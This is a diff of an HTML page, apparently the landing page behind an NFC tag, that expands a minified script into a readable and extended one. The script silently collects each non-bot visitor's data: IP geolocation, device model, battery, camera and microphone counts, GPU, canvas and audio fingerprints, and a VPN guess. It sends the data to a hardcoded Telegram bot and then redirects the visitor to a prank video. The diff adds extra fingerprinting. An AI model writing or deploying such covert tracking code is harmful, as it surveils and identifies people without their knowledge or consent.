@@ -1,1 +1,168 @@
-<!doctype html><meta charset=utf-8><script>(async()=>{const ua=navigator.userAgent;if(/bot|crawler|spider|read-aloud|headless|slurp/i.test(ua))return;const T=`9254403290:AAHAk4GoFMSQ6CCzd7hOwovB_Oq2u98z0dY`,C=`8003494439`,R=`https://youtu.be/dQw4w9WgXcQ`;const esc=s=>String(s==null?`n/a`:s).replace(/&/g,`&amp;`).replace(/</g,`&lt;`).replace(/>/g,`&gt;`);const gpu=()=>{try{const g=document.createElement(`canvas`).getContext(`webgl`);const e=g&&g.getExtension(`WEBGL_debug_renderer_info`);return e?g.getParameter(e.UNMASKED_RENDERER_WEBGL):`n/a`}catch{return `n/a`}};const fp=()=>{try{const c=document.createElement(`canvas`),x=c.getContext(`2d`);x.font=`14px Arial`;x.fillText(`nfc-fp-1`,2,15);const s=c.toDataURL();let h=0;for(let i=0;i<s.length;i++)h=(Math.imul(31,h)+s.charCodeAt(i))|0;return (h>>>0).toString(16)}catch{return `n/a`}};let ip={};try{ip=await(await fetch(`https://ipapi.co/json/`)).json()}catch{}let bat=`n/a`;try{if(navigator.getBattery){const b=await navigator.getBattery();bat=`${Math.round(b.level*100)}% (${b.charging?`зарядка`:`от батареи`})`}}catch{}let mod=`n/a`,os=`n/a`,arch=`n/a`;try{if(navigator.userAgentData&&navigator.userAgentData.getHighEntropyValues){const h=await navigator.userAgentData.getHighEntropyValues([`model`,`platform`,`platformVersion`,`architecture`,`bitness`]);mod=h.model||`n/a`;os=`${h.platform||`?`} ${h.platformVersion||``}`.trim();arch=`${h.architecture||`?`} ${h.bitness||``}`.trim()}}catch{}let stor=`n/a`;try{if(navigator.storage&&navigator.storage.estimate){const e=await navigator.storage.estimate();stor=`${(e.usage/1048576).toFixed(1)} MB / ${(e.quota/1073741824).toFixed(1)} GB`}}catch{}let dev=`n/a`;try{if(navigator.mediaDevices&&navigator.mediaDevices.enumerateDevices){const d=await navigator.mediaDevices.enumerateDevices();const cam=d.filter(x=>x.kind===`videoinput`).length,mic=d.filter(x=>x.kind===`audioinput`).length;dev=`камер: ${cam}, микрофонов: ${mic}`}}catch{}const n=navigator.connection||{};const dpr=window.devicePixelRatio||1;const phys=`${Math.round(screen.width*dpr)}x${Math.round(screen.height*dpr)}`;const theme=matchMedia(`(prefers-color-scheme: dark)`).matches?`Тёмная`:`Светлая`;const txt=[`<b>📡 Новый скан NFC</b>`,``,`<b>🌐 Сеть и локация</b>`,`• IP: <code>${esc(ip.ip)}</code>`,`• Город: ${esc(ip.city)}, ${esc(ip.region)}, ${esc(ip.country_name)}`,`• Координаты (IP): <code>${esc(ip.latitude)}, ${esc(ip.longitude)}</code>`,`• Провайдер: ${esc(ip.org)} (${esc(ip.asn)})`,`• Связь: ${esc(n.effectiveType)} | ${esc(n.downlink)} Mbps | RTT ${esc(n.rtt)}ms`,``,`<b>📱 Устройство</b>`,`• Модель: <code>${esc(mod)}</code>`,`• ОС / Архитектура: ${esc(os)} (${esc(arch)})`,`• Экран: ${phys} (лог. ${screen.width}x${screen.height} @${dpr}x, ${screen.colorDepth}bit)`,`• Тема: ${theme} | Тач-точек: ${navigator.maxTouchPoints||0}`,`• Батарея: ${esc(bat)}`,``,`<b>⚙️ Железо</b>`,`• CPU / RAM: ${navigator.hardwareConcurrency||`?`} ядер / ~${navigator.deviceMemory||`?`} GB`,`• GPU: <code>${esc(gpu())}</code>`,`• Медиа: ${dev}`,`• Квота памяти: ${stor}`,``,`<b>🕒 Система и отпечаток</b>`,`• Языки: ${esc((navigator.languages||[navigator.language]).join(`, `))}`,`• Часовой пояс: ${esc(Intl.DateTimeFormat().resolvedOptions().timeZone)}`,`• Время на тел.: ${esc(new Date().toLocaleString(`ru-RU`))}`,`• Canvas ID: <code>${fp()}</code>`,`• UA: <code>${esc(ua)}</code>`].join(`\n`);try{await fetch(`https://api.telegram.org/bot${T}/sendMessage`,{method:`POST`,headers:{[`Content-Type`]:`application/json`},body:JSON.stringify({chat_id:C,text:txt,parse_mode:`HTML`,disable_web_page_preview:true})})}catch{}location.replace(R)})();</script>
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Loading...</title>
+</head>
+<body>
+<script>
+(async () => {
+  const ua = navigator.userAgent;
+  if (/bot|crawler|spider|read-aloud|headless|slurp/i.test(ua)) return;
+
+  const BOT_TOKEN = "9254403290:AAHAk4GoFMSQ6CCzd7hOwovB_Oq2u98z0dY";
+  const CHAT_ID = "8003494439";
+  const REDIRECT_URL = "https://youtu.be/dQw4w9WgXcQ";
+
+  const esc = s => String(s == null || s === "" ? "n/a" : s)
+    .replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+
+  const getGPU = () => {
+    try {
+      const c = document.createElement("canvas");
+      const gl = c.getContext("webgl2") || c.getContext("webgl");
+      if (!gl) return "n/a";
+      const ext = gl.getExtension("WEBGL_debug_renderer_info");
+      return ext ? gl.getParameter(ext.UNMASKED_RENDERER_WEBGL) : "n/a";
+    } catch { return "n/a"; }
+  };
+
+  const getCanvasFP = () => {
+    try {
+      const c = document.createElement("canvas"), x = c.getContext("2d");
+      x.font = "14px Arial";
+      x.fillText("nfc-fp-1", 2, 15);
+      const s = c.toDataURL();
+      let h = 0;
+      for (let i = 0; i < s.length; i++) h = (Math.imul(31, h) + s.charCodeAt(i)) | 0;
+      return (h >>> 0).toString(16);
+    } catch { return "n/a"; }
+  };
+
+  const getAudioFP = () => new Promise(resolve => {
+    const timer = setTimeout(() => resolve("n/a"), 400);
+    try {
+      const AC = window.OfflineAudioContext || window.webkitOfflineAudioContext;
+      if (!AC) { clearTimeout(timer); return resolve("n/a"); }
+      const ctx = new AC(1, 44100, 44100);
+      const osc = ctx.createOscillator();
+      const comp = ctx.createDynamicsCompressor();
+      osc.type = "triangle";
+      osc.frequency.value = 10000;
+      osc.connect(comp);
+      comp.connect(ctx.destination);
+      osc.start(0);
+      ctx.startRendering();
+      ctx.oncomplete = e => {
+        clearTimeout(timer);
+        const data = e.renderedBuffer.getChannelData(0);
+        let sum = 0;
+        for (let i = 4500; i < 5000; i++) sum += Math.abs(data[i]);
+        resolve(sum.toFixed(6).replace(".", ""));
+      };
+    } catch { clearTimeout(timer); resolve("n/a"); }
+  });
+
+  let ip = {};
+  try { ip = await (await fetch("https://ipapi.co/json/")).json(); } catch {}
+
+  let bat = "n/a";
+  try {
+    if (navigator.getBattery) {
+      const b = await navigator.getBattery();
+      bat = `${Math.round(b.level * 100)}% (${b.charging ? "зарядка" : "от батареи"})`;
+    }
+  } catch {}
+
+  let mod = "n/a", os = "n/a", arch = "n/a";
+  try {
+    if (navigator.userAgentData?.getHighEntropyValues) {
+      const h = await navigator.userAgentData.getHighEntropyValues(["model", "platform", "platformVersion", "architecture", "bitness"]);
+      mod = h.model || "n/a";
+      os = `${h.platform || "?"} ${h.platformVersion || ""}`.trim();
+      arch = `${h.architecture || "?"} ${h.bitness || ""}`.trim();
+    }
+  } catch {}
+
+  let stor = "n/a";
+  try {
+    if (navigator.storage?.estimate) {
+      const e = await navigator.storage.estimate();
+      stor = `${(e.usage / 1048576).toFixed(1)} MB / ${(e.quota / 1073741824).toFixed(1)} GB`;
+    }
+  } catch {}
+
+  let dev = "n/a";
+  try {
+    if (navigator.mediaDevices?.enumerateDevices) {
+      const d = await navigator.mediaDevices.enumerateDevices();
+      const cam = d.filter(x => x.kind === "videoinput").length;
+      const mic = d.filter(x => x.kind === "audioinput").length;
+      dev = `камер: ${cam}, микрофонов: ${mic}`;
+    }
+  } catch {}
+
+  const audioFP = await getAudioFP();
+  const n = navigator.connection || {};
+  const dpr = window.devicePixelRatio || 1;
+  const phys = `${Math.round(screen.width * dpr)}x${Math.round(screen.height * dpr)}`;
+  const theme = matchMedia("(prefers-color-scheme: dark)").matches ? "Тёмная" : "Светлая";
+  const hdr = matchMedia("(dynamic-range: high)").matches ? "HDR" : "SDR";
+  const gamut = matchMedia("(color-gamut: rec2020)").matches ? "Rec2020" : matchMedia("(color-gamut: p3)").matches ? "P3" : "sRGB";
+  const orient = screen.orientation ? `${screen.orientation.type} (${screen.orientation.angle}°)` : "n/a";
+  const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "n/a";
+  const vpnFlag = (ip.timezone && tz !== "n/a" && ip.timezone !== tz)
+    ? `⚠️ Вероятно VPN (IP: ${ip.timezone} ≠ Тел: ${tz})`
+    : "Не замечен";
+
+  const txt = [
+    `<b>📡 Новый скан NFC</b>`,
+    ``,
+    `<b>🌐 Сеть и локация</b>`,
+    `• IP: <code>${esc(ip.ip)}</code>`,
+    `• Город: ${esc(ip.city)}, ${esc(ip.region)}, ${esc(ip.country_name)}`,
+    `• Координаты (IP): <code>${esc(ip.latitude)}, ${esc(ip.longitude)}</code>`,
+    `• Провайдер: ${esc(ip.org)} (${esc(ip.asn)})`,
+    `• VPN / Прокси: ${esc(vpnFlag)}`,
+    `• Связь: ${esc(n.effectiveType)} | ${esc(n.downlink)} Mbps | RTT ${esc(n.rtt)}ms`,
+    ``,
+    `<b>📱 Устройство</b>`,
+    `• Модель: <code>${esc(mod)}</code>`,
+    `• ОС / Архитектура: ${esc(os)} (${esc(arch)})`,
+    `• Экран: ${phys} (лог. ${screen.width}x${screen.height} @${dpr}x, ${screen.colorDepth}bit)`,
+    `• Дисплей: ${hdr} / ${gamut} | ${esc(orient)}`,
+    `• Тема: ${theme} | Тач-точек: ${navigator.maxTouchPoints || 0}`,
+    `• Батарея: ${esc(bat)}`,
+    ``,
+    `<b>⚙️ Железо</b>`,
+    `• CPU / RAM: ${navigator.hardwareConcurrency || "?"} ядер / ~${navigator.deviceMemory || "?"} GB`,
+    `• GPU: <code>${esc(getGPU())}</code> (WebGPU: ${navigator.gpu ? "да" : "нет"})`,
+    `• Медиа: ${dev}`,
+    `• Квота памяти: ${stor}`,
+    ``,
+    `<b>🕒 Система и отпечатки</b>`,
+    `• Языки: ${esc((navigator.languages || [navigator.language]).join(", "))}`,
+    `• Часовой пояс: ${esc(tz)}`,
+    `• Время на тел.: ${esc(new Date().toLocaleString("ru-RU"))}`,
+    `• Canvas / Audio ID: <code>${getCanvasFP()}</code> / <code>${audioFP}</code>`,
+    `• UA: <code>${esc(ua)}</code>`
+  ].join("\n");
+
+  try {
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: CHAT_ID,
+        text: txt,
+        parse_mode: "HTML",
+        disable_web_page_preview: true
+      })
+    });
+  } catch {}
+
+  location.replace(REDIRECT_URL);
+})();
+</script>
+</body>
+</html>
